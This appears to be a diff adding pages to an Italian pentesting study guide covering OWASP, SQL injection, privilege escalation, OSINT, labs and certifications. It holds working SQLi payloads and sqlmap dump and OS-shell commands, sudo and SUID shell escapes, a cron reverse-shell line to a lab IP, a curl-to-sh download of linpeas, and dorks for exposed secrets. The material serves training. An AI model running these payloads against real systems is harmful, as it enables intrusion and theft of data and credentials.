+    <div class="page-nav-btn right" onclick="showPage('enum-services')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Enumeration dei servizi</div>
+    </div>
+  </div>
+</div>
+
+<!-- OWASP TOP 10 -->
+<div class="page" id="page-owasp">
+  <h1>OWASP Top 10</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 3</span>
+    <span class="tag tag-time">4–6 settimane</span>
+  </div>
+
+  <p>OWASP Top 10 è la lista delle 10 categorie di vulnerabilità web più critiche. Non è una lista da memorizzare — è un curriculum. Ogni categoria va capita dalla radice, testata manualmente, e poi automatizzata.</p>
+
+  <table>
+    <tr><th>#</th><th>Vulnerabilità</th><th>Impatto massimo</th></tr>
+    <tr><td><code>A01</code></td><td>Broken Access Control</td><td>Accesso a dati/funzioni non autorizzate</td></tr>
+    <tr><td><code>A02</code></td><td>Cryptographic Failures</td><td>Furto dati sensibili in transito o a riposo</td></tr>
+    <tr><td><code>A03</code></td><td>Injection (SQLi, cmd, LDAP)</td><td>RCE, furto database completo</td></tr>
+    <tr><td><code>A04</code></td><td>Insecure Design</td><td>Logic flaw non patchabili</td></tr>
+    <tr><td><code>A05</code></td><td>Security Misconfiguration</td><td>Accesso non autorizzato, info disclosure</td></tr>
+    <tr><td><code>A06</code></td><td>Vulnerable Components</td><td>RCE da librerie con CVE note</td></tr>
+    <tr><td><code>A07</code></td><td>Auth & Session Failures</td><td>Account takeover, privilege escalation</td></tr>
+    <tr><td><code>A08</code></td><td>Software Integrity Failures</td><td>Supply chain attack, RCE</td></tr>
+    <tr><td><code>A09</code></td><td>Security Logging Failures</td><td>Attacchi non rilevabili</td></tr>
+    <tr><td><code>A10</code></td><td>SSRF</td><td>Accesso a rete interna, IMDS cloud</td></tr>
+  </table>
+
+  <div class="callout tip">
+    <div class="callout-icon">💡</div>
+    <div class="callout-content">
+      <strong>Risorsa fondamentale gratuita</strong>
+      PortSwigger Web Security Academy (portswigger.net/web-security) copre ogni categoria OWASP con lab interattivi. È la migliore risorsa gratuita per web hacking — usala come curriculum principale per questa fase.
+    </div>
+  </div>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('burp')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Burp Suite</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('sqli')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">SQL Injection</div>
+    </div>
+  </div>
+</div>
+
+<!-- SQLI -->
+<div class="page" id="page-sqli">
+  <h1>SQL Injection</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 3</span>
+    <span class="tag tag-time">1–2 settimane</span>
+  </div>
+
+  <p>SQL Injection è la vulnerabilità più devastante nel web. Un SQLi non patchato può significare: dump completo del database, bypass autenticazione, lettura di file di sistema, e in alcuni casi Remote Code Execution.</p>
+
+  <div class="callout danger">
+    <div class="callout-icon">⚠️</div>
+    <div class="callout-content">
+      <strong>Prima di automatizzare con SQLMap</strong>
+      Impara a fare SQLi manualmente. Se non capisci cosa fa ogni payload, non capirai i risultati e non saprai cosa fare quando l'automazione fallisce. L'automazione viene dopo la comprensione.
+    </div>
+  </div>
+
+  <h2>Perché funziona SQLi</h2>
+  <div class="code-header"><span>sql — il problema fondamentale</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">-- Codice vulnerabile (PHP):</span>
+<span class="cm">-- $query = "SELECT * FROM users WHERE username='$_GET[user]' AND password='$pass'";</span>
+
+<span class="cm">-- Input normale: user=admin</span>
+SELECT * FROM users WHERE username=<span class="st">'admin'</span> AND password=<span class="st">'...'</span>
+
+<span class="cm">-- Input malevolo: user=admin'--</span>
+SELECT * FROM users WHERE username=<span class="st">'admin'</span><span class="cm">--' AND password='...'</span>
+<span class="cm">-- Il -- commenta il resto → password ignorata → login come admin</span>
+
+<span class="cm">-- Input malevolo: user=' OR '1'='1</span>
+SELECT * FROM users WHERE username=<span class="st">'' OR '1'='1'</span> AND password=<span class="st">'...'</span>
+<span class="cm">-- '1'='1' è sempre vero → ritorna tutti gli utenti</span></code></pre>
+
+  <h2>Tipi di SQLi</h2>
+  <h3>1. Error-based SQLi</h3>
+  <div class="code-header"><span>sql — error-based (MySQL)</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">-- Test: aggiungi un apice singolo</span>
+' → errore SQL visibile nella pagina? → vulnerabile
+
+<span class="cm">-- Estrai versione MySQL da errore</span>
+<span class="st">' AND extractvalue(1,concat(0x7e,version()))--</span>
+<span class="st">' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--</span></code></pre>
+
+  <h3>2. UNION-based SQLi</h3>
+  <div class="code-header"><span>sql — union-based step by step</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">-- Step 1: trova il numero di colonne</span>
+<span class="st">' ORDER BY 1--</span>   <span class="cm">→ ok</span>
+<span class="st">' ORDER BY 2--</span>   <span class="cm">→ ok</span>
+<span class="st">' ORDER BY 3--</span>   <span class="cm">→ errore → 2 colonne</span>
+
+<span class="cm">-- Step 2: trova colonne visibili</span>
+<span class="st">' UNION SELECT NULL,NULL--</span>
+<span class="st">' UNION SELECT 'test1','test2'--</span>  <span class="cm">→ dove appare 'test1'/'test2' nella pagina?</span>
+
+<span class="cm">-- Step 3: estrai dati dal database</span>
+<span class="st">' UNION SELECT version(),database()--</span>
+<span class="st">' UNION SELECT user(),@@hostname--</span>
+
+<span class="cm">-- Step 4: enumera tabelle</span>
+<span class="st">' UNION SELECT table_name,NULL FROM information_schema.tables WHERE table_schema=database()--</span>
+
+<span class="cm">-- Step 5: enumera colonne di una tabella</span>
+<span class="st">' UNION SELECT column_name,NULL FROM information_schema.columns WHERE table_name='users'--</span>
+
+<span class="cm">-- Step 6: dump dei dati</span>
+<span class="st">' UNION SELECT username,password FROM users--</span></code></pre>
+
+  <h3>3. Blind SQLi</h3>
+  <div class="code-header"><span>sql — blind boolean-based</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm">-- Non vedi errori né dati, ma il comportamento della pagina cambia</span>
+
+<span class="cm">-- Test: condizione vera vs falsa</span>
+<span class="st">' AND 1=1--</span>   <span class="cm">→ pagina normale (vero)</span>
+<span class="st">' AND 1=2--</span>   <span class="cm">→ pagina diversa/vuota (falso) → blind SQLi!</span>
+
+<span class="cm">-- Estrai caratteri del database (lettera per lettera)</span>
+<span class="st">' AND SUBSTRING(database(),1,1)='a'--</span>  <span class="cm">→ vero o falso?</span>
+<span class="st">' AND SUBSTRING(database(),1,1)='b'--</span>  <span class="cm">→ vero o falso?</span>
+<span class="cm">-- Continua per ogni carattere → automatizza con Python</span>
+
+<span class="cm">-- Time-based blind (quando non c'è differenza visiva)</span>
+<span class="st">' AND SLEEP(5)--</span>               <span class="cm">→ MySQL: ritardo 5 sec = vulnerabile</span>
+<span class="st">' AND IF(1=1,SLEEP(5),0)--</span>     <span class="cm">→ condizionale</span>
+<span class="st">' ; WAITFOR DELAY '0:0:5'--</span>    <span class="cm">→ MSSQL</span></code></pre>
+
+  <h2>SQLMap — automazione</h2>
+  <div class="code-header"><span>bash — SQLMap workflow</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Test base su URL con parametro GET</span>
+sqlmap -u "http://target/page?id=1"
+
+<span class="cm"># Test su richiesta POST (salva la richiesta da Burp Suite)</span>
+sqlmap -r request.txt
+
+<span class="cm"># Specifica il DBMS per risultati più veloci</span>
+sqlmap -u "http://target/page?id=1" --dbms=mysql
+
+<span class="cm"># Dump database corrente</span>
+sqlmap -u "..." --current-db
+sqlmap -u "..." -D nome_db --tables
+sqlmap -u "..." -D nome_db -T users --columns
+sqlmap -u "..." -D nome_db -T users -C username,password --dump
+
+<span class="cm"># Con cookie di sessione</span>
+sqlmap -u "http://target/page?id=1" --cookie="session=abc123"
+
+<span class="cm"># Bypass WAF</span>
+sqlmap -u "..." --tamper=space2comment,between,randomcase
+
+<span class="cm"># OS shell (se il DB ha i privilegi)</span>
+sqlmap -u "..." --os-shell</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('owasp')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">OWASP Top 10</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('xss')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">XSS & Client-side</div>
+    </div>
+  </div>
+</div>
+
+<!-- PRIVESC -->
+<div class="page" id="page-privesc">
+  <h1>Privilege Escalation</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 4</span>
+    <span class="tag tag-time">2–3 settimane</span>
+  </div>
+
+  <p>Hai un foothold su un sistema con privilegi limitati. Il passo successivo è diventare root (Linux) o SYSTEM/Administrator (Windows). Questo richiede un'enumerazione meticolosa — ci sono decine di vettori diversi.</p>
+
+  <h2>Linux PrivEsc</h2>
+
+  <h3>Sudo misconfiguration</h3>
+  <div class="code-header"><span>bash — sudo enumeration</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Vedi cosa puoi eseguire come sudo</span>
+sudo -l
+
+<span class="cm"># Output esempio:</span>
+<span class="cm"># (ALL) NOPASSWD: /usr/bin/vim</span>
+<span class="cm"># → puoi eseguire vim come root senza password</span>
+
+<span class="cm"># GTFOBins: sito con escape per ogni binario Unix</span>
+<span class="cm"># vim → shell da vim:</span>
+sudo vim -c ':!bash'
+
+<span class="cm"># find → shell da find:</span>
+sudo find / -exec bash \; -quit
+
+<span class="cm"># python → shell da python:</span>
+sudo python3 -c 'import os; os.system("/bin/bash")'
+
+<span class="cm"># nmap (versioni vecchie) → interactive mode:</span>
+sudo nmap --interactive
+<span class="cm"># poi: !bash</span></code></pre>
+
+  <h3>SUID binaries</h3>
+  <div class="code-header"><span>bash — SUID exploitation</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Trova tutti i binari SUID</span>
+find / -perm -4000 -type f 2>/dev/null
+
+<span class="cm"># Confronta con GTFOBins per vedere quali hanno escape</span>
+<span class="cm"># Comuni: bash, find, vim, python, perl, nmap, cp, mv</span>
+
+<span class="cm"># Esempio: /bin/bash con SUID</span>
+bash -p      <span class="cm"># -p preserva EUID → shell root</span>
+
+<span class="cm"># Esempio: /usr/bin/find con SUID</span>
+find . -exec bash -p \; -quit</code></pre>
+
+  <h3>Cron jobs</h3>
+  <div class="code-header"><span>bash — cron enumeration</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Cron jobs globali</span>
+cat /etc/crontab
+ls -la /etc/cron.*
+crontab -l    <span class="cm"># cron dell'utente corrente</span>
+
+<span class="cm"># Monitora processi per trovare cron job non visibili</span>
+<span class="cm"># Strumento: pspy (process spy senza root)</span>
+./pspy64    <span class="cm"># scaricalo da https://github.com/DominicBreuker/pspy</span>
+
+<span class="cm"># Scenario: root esegue ogni minuto uno script scrivibile da te</span>
+<span class="cm"># /etc/crontab:</span>
+<span class="cm"># * * * * * root /opt/backup.sh</span>
+
+ls -la /opt/backup.sh    <span class="cm"># è scrivibile?</span>
+echo "bash -i >& /dev/tcp/192.168.56.1/4444 0>&1" >> /opt/backup.sh
+<span class="cm"># Aspetta 1 minuto → shell root sul tuo listener</span></code></pre>
+
+  <h2>Windows PrivEsc</h2>
+  <h3>Token Impersonation</h3>
+  <div class="code-header"><span>cmd/powershell — token impersonation</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Da Meterpreter: usa JuicyPotato/PrintSpoofer se SeImpersonate è abilitato</span>
+whoami /priv   <span class="cm"># cerca SeImpersonatePrivilege o SeAssignPrimaryTokenPrivilege</span>
+
+<span class="cm"># PrintSpoofer (Windows 10/Server 2016+)</span>
+PrintSpoofer.exe -i -c cmd
+
+<span class="cm"># JuicyPotato (Windows Server 2016/2019)</span>
+JuicyPotato.exe -l 1337 -p cmd.exe -t * -c {CLSID}</code></pre>
+
+  <h2>Tool di enumerazione automatica</h2>
+  <div class="callout tip">
+    <div class="callout-icon">💡</div>
+    <div class="callout-content">
+      <strong>Usa sempre i tool di automazione come punto di partenza</strong>
+      LinPEAS e WinPEAS raccolgono centinaia di informazioni in pochi secondi. Ma impara prima a fare l'enumerazione manualmente — così capisci cosa stanno cercando.
+    </div>
+  </div>
+
+  <div class="code-header"><span>bash — LinPEAS e WinPEAS</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># LinPEAS — scarica ed esegui su target Linux</span>
+<span class="cm"># Sul tuo Kali, avvia server HTTP:</span>
+python3 -m http.server 8080
+
+<span class="cm"># Sul target Linux:</span>
+curl http://192.168.56.1:8080/linpeas.sh | sh
+<span class="cm"># oppure</span>
+wget http://192.168.56.1:8080/linpeas.sh && chmod +x linpeas.sh && ./linpeas.sh
+
+<span class="cm"># WinPEAS — sul target Windows (PowerShell)</span>
+iwr -uri http://192.168.56.1:8080/winPEAS.exe -outfile winpeas.exe
+.\winpeas.exe
+
+<span class="cm"># linux-exploit-suggester: suggerisce exploit kernel</span>
+./linux-exploit-suggester.sh
+<span class="cm"># Cerca CVE con exploit pubblici per la versione kernel</span></code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('evasion')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">AV/EDR Evasion</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('persistence')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Persistence</div>
+    </div>
+  </div>
+</div>
+
+<!-- CERTS -->
+<div class="page" id="page-certs">
+  <h1>Percorso certificazioni</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Fase 5</span>
+    <span class="tag tag-time">Continuo</span>
+  </div>
+
+  <p>Le certificazioni non sono l'obiettivo — sono la validazione delle competenze che stai costruendo. Scegli in base al tuo obiettivo professionale.</p>
+
+  <h2>Percorso consigliato</h2>
+  <div class="steps">
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>eJPT — eLearnSecurity Junior Penetration Tester</h4>
+        <p>Punto di partenza ideale. Esame pratico su lab, copre tutto il ciclo base di pentesting. Costo: ~200€. Tempo prep: 2–3 mesi dopo le basi. Fornito da INE Security.</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>CompTIA Security+ (opzionale)</h4>
+        <p>Utile per contesti corporate e posizioni entry-level. Più teoria che pratica. Riconosciuto dal DoD americano. Costo: ~350€.</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>OSCP — Offensive Security Certified Professional</h4>
+        <p>Il gold standard del settore. 24 ore di esame pratico su macchine reali. Richiede 5 compromissioni complete con report. Costo: ~1500€ (include corso PWK). Tempo prep: 6–12 mesi seri dopo le basi.</p>
+      </div>
+    </div>
+    <div class="step">
+      <div class="step-num"></div>
+      <div class="step-content">
+        <h4>Specializzazioni avanzate</h4>
+        <p><strong>OSEP</strong> (evasion/AD avanzato), <strong>BSCP</strong> (Burp Suite web expert), <strong>CRTO</strong> (red team ops con Cobalt Strike), <strong>OSWE</strong> (web expert), <strong>OSED</strong> (exploit dev). Scegli in base all'area che vuoi approfondire.</p>
+      </div>
+    </div>
+  </div>
+
+  <h2>Bug Bounty — guadagnare praticando</h2>
+  <p>Prima di OSCP, considera di iniziare con i bug bounty. Ti danno autorizzazione legale a testare sistemi reali, e puoi guadagnare mentre impari.</p>
+  <ul>
+    <li><strong>HackerOne</strong> — piattaforma principale, molti programmi pubblici per iniziare</li>
+    <li><strong>Bugcrowd</strong> — simile a HackerOne, buoni programmi per principianti</li>
+    <li><strong>Intigriti</strong> — focus europeo, buona alternativa</li>
+    <li><strong>Inizia con programmi VDP</strong> (Vulnerability Disclosure Program) — nessun reward ma nessuna competizione</li>
+  </ul>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('reporting')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Report writing</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('labs')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Lab & piattaforme</div>
+    </div>
+  </div>
+</div>
+
+<!-- LABS -->
+<div class="page" id="page-labs">
+  <h1>Lab & piattaforme di pratica</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Sempre attivo</span>
+    <span class="tag tag-time">Ogni giorno</span>
+  </div>
+
+  <p>La pratica quotidiana è l'unica cosa che trasforma la teoria in competenza. Anche 30–60 minuti al giorno su una macchina di lab costruiscono muscle memory impossibile da ottenere solo studiando.</p>
+
+  <div class="tool-grid">
+    <div class="tool-card">
+      <div class="tool-name">HackTheBox</div>
+      <div class="tool-desc">Macchine realistiche, community attiva, path guidati. Free tier + VIP (14€/mese).</div>
+      <div class="tool-tag">hackthebox.com</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">TryHackMe</div>
+      <div class="tool-desc">Più guidato di HTB. Ottimo per iniziare. Rooms tematiche per ogni argomento.</div>
+      <div class="tool-tag">tryhackme.com</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">PortSwigger Academy</div>
+      <div class="tool-desc">Il migliore per web hacking. Gratuito. Lab interattivi per ogni vuln OWASP.</div>
+      <div class="tool-tag">portswigger.net/web-security</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">VulnHub</div>
+      <div class="tool-desc">VM scaricabili gratis. Fai girare su VirtualBox/VMware nel tuo lab.</div>
+      <div class="tool-tag">vulnhub.com</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">PentesterLab</div>
+      <div class="tool-desc">Web focus con badge verificabili. Ottimo curriculum strutturato.</div>
+      <div class="tool-tag">pentesterlab.com</div>
+    </div>
+    <div class="tool-card">
+      <div class="tool-name">CTFtime</div>
+      <div class="tool-desc">Calendario CTF globale. Partecipa a competizioni per testare le competenze.</div>
+      <div class="tool-tag">ctftime.org</div>
+    </div>
+  </div>
+
+  <h2>Dove iniziare — percorso guidato</h2>
+  <ul>
+    <li><strong>Settimane 1–4:</strong> TryHackMe — percorso "Pre-Security" poi "SOC Level 1"</li>
+    <li><strong>Mesi 2–3:</strong> PortSwigger Academy — completa tutti i lab di SQLi, XSS, SSRF</li>
+    <li><strong>Mesi 3+:</strong> HackTheBox Starting Point (macchine guidate) poi macchine easy</li>
+    <li><strong>Parallelo:</strong> VulnHub per le macchine offline nel tuo lab fisico</li>
+    <li><strong>Sempre:</strong> il tuo lab con Metasploitable e DVWA per esperimenti liberi</li>
+  </ul>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('certs')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Percorso certificazioni</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('resources')">
+      <div class="nav-btn-label">Prossimo →</div>
+      <div class="nav-btn-title">Libri & risorse</div>
+    </div>
+  </div>
+</div>
+
+<!-- RESOURCES -->
+<div class="page" id="page-resources">
+  <h1>Libri & risorse</h1>
+  <div class="page-meta">
+    <span class="tag tag-phase">Riferimento</span>
+  </div>
+
+  <h2>Libri fondamentali</h2>
+  <table>
+    <tr><th>Titolo</th><th>Area</th><th>Livello</th></tr>
+    <tr><td><strong>Penetration Testing</strong> — Georgia Weidman</td><td>Generale</td><td>Principiante</td></tr>
+    <tr><td><strong>The Web Application Hacker's Handbook</strong></td><td>Web</td><td>Intermedio</td></tr>
+    <tr><td><strong>Hacking: The Art of Exploitation</strong> — Erickson</td><td>Exploit dev</td><td>Avanzato</td></tr>
+    <tr><td><strong>The Hacker Playbook 3</strong> — Peter Kim</td><td>Red team</td><td>Intermedio</td></tr>
+    <tr><td><strong>Real-World Bug Hunting</strong> — Peter Yaworski</td><td>Bug bounty</td><td>Principiante</td></tr>
+    <tr><td><strong>Network Security Assessment</strong> — McNab</td><td>Network</td><td>Intermedio</td></tr>
+  </table>
+
+  <h2>Risorse online gratuite</h2>
+  <ul>
+    <li><strong>GTFOBins</strong> (gtfobins.github.io) — escape da binari Unix per privesc</li>
+    <li><strong>LOLBAS</strong> (lolbas-project.github.io) — Living Off the Land Binaries Windows</li>
+    <li><strong>PayloadsAllTheThings</strong> (github.com/swisskyrepo) — payload per ogni vulnerabilità</li>
+    <li><strong>HackTricks</strong> (book.hacktricks.xyz) — enciclopedia di tecniche di hacking</li>
+    <li><strong>ExploitDB</strong> (exploit-db.com) — database pubblico di exploit</li>
+    <li><strong>CVE Details</strong> — database CVE con scoring e PoC</li>
+    <li><strong>IppSec YouTube</strong> — walkthrough di macchine HackTheBox retirate</li>
+    <li><strong>0xdf hacks stuff</strong> (0xdf.gitlab.io) — writeup dettagliati e metodologia</li>
+  </ul>
+
+  <h2>Tool essenziali — riferimento rapido</h2>
+  <div class="badge-row">
+    <span class="badge badge-red">nmap</span>
+    <span class="badge badge-red">metasploit</span>
+    <span class="badge badge-amber">burp suite</span>
+    <span class="badge badge-amber">sqlmap</span>
+    <span class="badge badge-blue">wireshark</span>
+    <span class="badge badge-blue">bettercap</span>
+    <span class="badge badge-green">hashcat</span>
+    <span class="badge badge-green">john</span>
+    <span class="badge badge-purple">bloodhound</span>
+    <span class="badge badge-purple">crackmapexec</span>
+    <span class="badge badge-cyan">gobuster</span>
+    <span class="badge badge-cyan">ffuf</span>
+  </div>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('labs')">
+      <div class="nav-btn-label">← Precedente</div>
+      <div class="nav-btn-title">Lab & piattaforme</div>
+    </div>
+    <div class="page-nav-btn right" onclick="showPage('home')">
+      <div class="nav-btn-label">↑ Torna all'inizio</div>
+      <div class="nav-btn-title">Overview & Roadmap</div>
+    </div>
+  </div>
+</div>
+
+<!-- Stub pages for remaining nav items -->
+<div class="page" id="page-osint">
+  <h1>OSINT passivo</h1>
+  <div class="page-meta"><span class="tag tag-phase">Fase 1</span><span class="tag tag-time">2–3 settimane</span></div>
+  <p>La ricognizione passiva raccoglie informazioni pubbliche senza mai toccare i sistemi target. Zero traffico verso il target = zero possibilità di rilevamento.</p>
+  <h2>Google Dorking</h2>
+  <div class="code-header"><span>google dorks — operatori avanzati</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Trova sottodomini</span>
+site:target.com -www
+
+<span class="cm"># Trova file esposti</span>
+site:target.com filetype:pdf
+site:target.com filetype:xls OR filetype:xlsx
+site:target.com filetype:sql
+site:target.com filetype:bak
+
+<span class="cm"># Trova pagine di login</span>
+site:target.com inurl:login OR inurl:admin OR inurl:dashboard
+
+<span class="cm"># Trova configurazioni esposte</span>
+site:target.com inurl:.env
+site:target.com "DB_PASSWORD"
+site:target.com "api_key" OR "api_secret"
+
+<span class="cm"># Trova directory listing</span>
+site:target.com intitle:"index of"
+
+<span class="cm"># Trova errori che rivelano tecnologie</span>
+site:target.com "PHP Warning" OR "MySQL Error"
+site:target.com intext:"powered by WordPress"</code></pre>
+
+  <h2>Shodan — il motore di ricerca per dispositivi</h2>
+  <div class="code-header"><span>shodan — query utili</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Cerca per organizzazione</span>
+org:"Target Company Name"
+
+<span class="cm"># Cerca per hostname</span>
+hostname:target.com
+
+<span class="cm"># Dispositivi con porte specifiche esposte</span>
+org:"Target" port:3389    <span class="cm"># RDP esposto</span>
+org:"Target" port:22      <span class="cm"># SSH esposto</span>
+org:"Target" port:445     <span class="cm"># SMB esposto (pericoloso!)</span>
+
+<span class="cm"># Versioni software vulnerabili</span>
+org:"Target" "Apache/2.2"
+org:"Target" "openssh 5"
+
+<span class="cm"># Da riga di comando con Shodan CLI</span>
+shodan search --fields ip_str,port,org,hostnames "org:Target"</code></pre>
+
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('python')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Python per il pentester</div></div>
+    <div class="page-nav-btn right" onclick="showPage('dns-enum')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">DNS & subdomain enum</div></div>
+  </div>
+</div>
+
+<div class="page" id="page-dns-enum">
+  <h1>DNS & subdomain enumeration</h1>
+  <div class="page-meta"><span class="tag tag-phase">Fase 1</span><span class="tag tag-time">1 settimana</span></div>
+  <p>I sottodomini sono spesso la superficie d'attacco più trascurata. Un sottodominio dimenticato su un server di staging può avere vulnerabilità che il sito principale non ha.</p>
+  <div class="code-header"><span>bash — subdomain enumeration completa</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># Subfinder — enumerazione passiva da fonti pubbliche</span>
+subfinder -d target.com -o subs.txt -v
+
+<span class="cm"># Amass — il più completo (passivo + attivo)</span>
+amass enum -passive -d target.com -o amass_passive.txt
+amass enum -active -d target.com -o amass_active.txt
+
+<span class="cm"># dnsrecon — zone transfer + brute force</span>
+dnsrecon -d target.com -t axfr          <span class="cm"># prova zone transfer</span>
+dnsrecon -d target.com -t brt \
+  -D /opt/SecLists/Discovery/DNS/subdomains-top1million-5000.txt
+
+<span class="cm"># MassDNS — risolve migliaia di sottodomini in parallelo</span>
+<span class="cm"># Prima genera una lista, poi risolvi</span>
+cat /opt/SecLists/Discovery/DNS/subdomains-top1million-20000.txt \
+  | sed 's/$/.target.com/' > candidates.txt
+massdns -r /opt/SecLists/Miscellaneous/dns-resolvers.txt \
+  -t A -o S candidates.txt > resolved.txt
+
+<span class="cm"># httprobe — verifica quali sottodomini hanno HTTP/HTTPS attivo</span>
+cat subs.txt | httprobe</code></pre>
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('osint')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">OSINT passivo</div></div>
+    <div class="page-nav-btn right" onclick="showPage('footprinting')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Footprinting attivo</div></div>
+  </div>
+</div>
+
+<div class="page" id="page-footprinting">
+  <h1>Footprinting attivo</h1>
+  <div class="page-meta"><span class="tag tag-phase">Fase 1</span><span class="tag tag-time">1 settimana</span></div>
+  <p>A differenza dell'OSINT passivo, il footprinting attivo tocca i sistemi target. Lasci tracce nei log, ma ottieni informazioni più precise.</p>
+  <div class="code-header"><span>bash — footprinting attivo</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div>
+  <pre><code><span class="cm"># theHarvester — email, sottodomini, IP da fonti pubbliche</span>
+theHarvester -d target.com -b all -l 500
+
+<span class="cm"># Whois — informazioni registrante dominio</span>
+whois target.com
+whois 93.184.216.34    <span class="cm"># reverse whois su IP</span>
+
+<span class="cm"># Shodan da CLI per IP specifici</span>
+shodan host 93.184.216.34
+
+<span class="cm"># Certificate transparency — trova sottodomini da certificati TLS</span>
+curl "https://crt.sh/?q=%.target.com&output=json" | jq '.[].name_value' | sort -u
+
+<span class="cm"># LinkedIn / GitHub recon (manuale + tool)</span>
+<span class="cm"># - truffleHog: cerca segreti nei repo GitHub</span>
+trufflehog git https://github.com/target-company/repo
+
+<span class="cm"># - gitleaks: altro tool per secret scanning</span>
+gitleaks detect --source=. --report-format json</code></pre>
+  <div class="page-nav">
+    <div class="page-nav-btn" onclick="showPage('dns-enum')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">DNS & subdomain enum</div></div>
+    <div class="page-nav-btn right" onclick="showPage('nmap')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Nmap in profondità</div></div>
+  </div>
+</div>
+
+<!-- Remaining stub pages -->
+<div class="page" id="page-enum-services"><h1>Enumeration dei servizi</h1><div class="page-meta"><span class="tag tag-phase">Fase 2</span><span class="tag tag-time">2–3 settimane</span></div><p>Vedi il capitolo Protocolli fondamentali per SMB, SSH, SNMP. Questa sezione approfondisce LDAP, RPC e database.</p><div class="page-nav"><div class="page-nav-btn" onclick="showPage('nmap')"><div class="nav-btn-label">← Precedente</div><div class="nav-btn-title">Nmap</div></div><div class="page-nav-btn right" onclick="showPage('burp')"><div class="nav-btn-label">Prossimo →</div><div class="nav-btn-title">Burp Suite</div></div></div></div>
+
+<div class="page" id="page-burp"><h1>Burp Suite</h1><div class="page-meta"><span class="tag tag-phase">Fase 2</span><span class="tag tag-time">2–3 settimane</span></div><p>Burp Suite è il proxy HTTP del pentester. Intercetta, modifica e replay ogni richiesta HTTP/S tra browser e server. Usalo ogni giorno finché non diventa naturale.</p><div class="code-header"><span>setup — Burp Suite proxy</span><button class="copy-btn" onclick="copyCode(this)">copy</button></div><pre><code><span class="cm"># Configura proxy su browser: 127.0.0.1:8080</span>
+<span class="cm"># Installa il certificato CA di Burp per intercettare HTTPS:</span>
+<span class="cm"># Vai su http://burpsuite → Download CA Certificate</span>
+<span class="cm"># Importa in Firefox: Preferences > Certificates > Import</span>
+
+<span class="cm"># Tab principali:</span>
+<span class="cm"># Proxy → Intercept: on/off intercettazione</span>
+<span class="cm"># Repeater: modifica e reinvia richieste manualmente</span>
+<span class="cm"># Intruder: fuzzing automatico (brute force, SQLi, XSS)</span>
+<span class="cm"># Scanner (Pro): vulnerability scan automatico</span>
+<span class="cm"># Decoder: encode/decode URL, Base64, HTML, hex</span>
